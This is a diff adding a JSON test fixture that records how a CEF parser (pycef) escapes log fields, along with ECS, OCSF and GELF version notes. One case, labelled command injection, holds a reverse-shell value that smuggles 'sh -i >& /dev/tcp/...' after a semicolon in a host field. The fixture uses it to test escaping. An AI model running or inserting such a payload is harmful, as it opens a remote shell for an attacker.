@@ -1,0 +1,33 @@
+{
+ "source": "incident.TIMELINE (cloud_native/log/_script/incident.py), one record per event, pod countryinfo-7d9f8b6c5d-x2k4p",
+ "pycef 1.11": {
+  "cmd-injection cs1 (query)": {
+   "spec": "host=127.0.0.1;sh -i >& /dev/tcp/203.0.113.66/4444 0>&1",
+   "pycef": "host\\=127.0.0.1;sh -i >& /dev/tcp/203.0.113.66/4444 0>&1"
+  },
+  "escape-test line": {
+   "spec": {
+    "Name": "Pipe | and backslash \\ in header",
+    "msg": "line one\nline two equals=sign backslash\\ end",
+    "raw": "a|b"
+   },
+   "pycef": {
+    "DeviceVendor": "Test Files",
+    "DeviceProduct": "countryinfo-sensor",
+    "DeviceVersion": "1.0",
+    "DeviceEventClassID": "escape-test",
+    "Name": "",
+    "DeviceName": "",
+    "CEFVersion": "0",
+    "header|3|msg": "line one\\nline two equals\\=sign backslash\\\\ end",
+    "raw": "a|b"
+   }
+  }
+ },
+ "versions": {
+  "ECS": "8.17.0",
+  "OCSF": "1.4.0",
+  "GELF": "1.1"
+ },
+ "gelf_zlib.bin": "one GELF message (cmd-injection) as a zlib-compressed UDP payload"
+}
